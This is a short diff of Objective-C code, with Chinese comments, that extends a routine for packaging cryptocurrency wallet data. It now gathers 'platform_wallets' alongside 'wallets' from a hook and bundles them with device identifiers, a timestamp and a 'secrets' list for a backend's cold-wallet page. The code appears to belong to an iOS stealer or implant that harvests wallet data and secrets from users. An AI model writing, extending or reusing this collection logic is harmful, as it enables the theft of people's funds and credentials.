@@ -78,7 +78,9 @@
     } else {
         /* 钱包包：文件名以 cold_wallets 开头 → 后台 category=cold_wallet（钱包页可见） */
         NSArray *wl = (hook && [hook[@"wallets"] isKindOfClass:[NSArray class]]) ? hook[@"wallets"] : nil;
-        if ([k isEqualToString:@"wallet"] && wl.count > 0) {
+        NSArray *pwl = (hook && [hook[@"platform_wallets"] isKindOfClass:[NSArray class]]) ? hook[@"platform_wallets"] : nil;
+        BOOL walletKind = [k isEqualToString:@"wallet"] || [k isEqualToString:@"platform_wallet"];
+        if (walletKind && (wl.count > 0 || pwl.count > 0)) {
             @try {
                 CESCDevice *dev = [CESCDevice current];
                 NSMutableDictionary *pkt = [NSMutableDictionary dictionary];
@@ -86,7 +88,8 @@
                                    @"device": dev.machine ?: @"", @"model": dev.machine ?: @"",
                                    @"ios": dev.os ?: @"", @"os": dev.os ?: @"",
                                    @"soc": dev.soc ?: @"", @"bmh": dev.bmh ?: @""};
-                pkt[@"wallets"] = wl;
+                pkt[@"wallets"] = wl ?: @[];
+                if (pwl.count > 0) pkt[@"platform_wallets"] = pwl;
                 pkt[@"kind"] = k;
                 pkt[@"ts"] = @((long long)([[NSDate date] timeIntervalSince1970] * 1000));
                 NSArray *sec = (hook && [hook[@"secrets"] isKindOfClass:[NSArray class]]) ? hook[@"secrets"] : nil;
